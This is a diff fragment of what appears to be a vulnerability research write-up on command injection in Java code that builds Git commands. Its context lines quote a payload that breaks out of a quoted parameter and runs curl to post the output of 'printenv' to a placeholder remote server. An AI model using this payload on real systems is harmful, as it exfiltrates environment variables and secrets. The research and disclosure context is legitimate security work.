@@ -19,6 +19,7 @@ While examining the classes responsible for constructing the Git commands, I cam
 </figure>
 
 Reusing the same payload technique from my 2024 research to work around the Java `wrapQuotes…` method, I crafted the following payload for both vulnerable parameters.
+
 ```"Test";curl -X POST -d "`printenv`" "https://:remoteServer.com/"```
 
 <figure>
